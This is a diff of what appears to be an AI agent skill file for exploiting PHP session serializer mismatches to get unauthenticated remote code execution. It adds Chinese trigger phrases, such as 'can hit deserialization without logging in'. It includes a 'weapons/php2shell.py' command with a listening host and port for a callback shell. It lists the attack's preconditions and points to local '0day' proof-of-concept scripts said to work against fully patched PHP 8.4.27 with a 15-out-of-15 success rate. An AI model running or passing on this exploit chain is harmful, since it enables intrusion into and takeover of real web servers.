@@ -1,5 +1,6 @@
 ---
 name: php-session-handler-gap-rce
+aliases: ["不同目录session反序列化", "改个目录就触发反序列化", "session处理器配置不一样", "没登录也能打反序列化"]
 description: "Use when PHP session serialize_handler differs per-dir/vhost - unauth object injection to RCE."
 ---
 
@@ -115,7 +116,7 @@ python3 weapons/php2shell.py --target https://target/ --lhost <你的IP> --lport
 
 三个前置（官方 2026-11-19 口径，已扩宽）：服务端 `session.serialize_handler` = `php_binary`/`php_serialize` + 应用在 `session_start()` 前 `ini_set()` 切 `php` + `session.upload_progress.enabled=1`（默认）。扩宽点：**不再需要运行时换 serializer** —— 分开的应用 / pool / CLI 任务用不同 serializer 共享同一 session store 就够。
 
-两套独立 PoC（本地落点 `/root/TGSEC-Qtzuu/domains/0day-exploits/php-2026-11/115560-serializer-mismatch/`）：
+两套独立 PoC（本地落点 `<REPO>/domains/0day-exploits/php-2026-11/115560-serializer-mismatch/`）：
 
 - `googlesky_poc.py` + `googlesky_exploit.py` — 完整链，`php:8.4.27-apache`（**已打全 PHP2Shell 补丁**）验证仍中；附 Docker lab 双 env（`googlesky_99-vuln.ini` / 99-mitigated.ini）
 - `b63_exploit_readable.py`(346 行) / `b63_exploit_opt.py`(286 行) — 第二套独立实现，10 份证据含 `08-reliability-15-of-15.txt`（**15/15 成功率**）、`03-direct-rce-cleanup0.txt`、`04-race-rce-default-cleanup.txt`、`09-key-length-ceiling.txt`、`10-exit-code-matrix.txt`
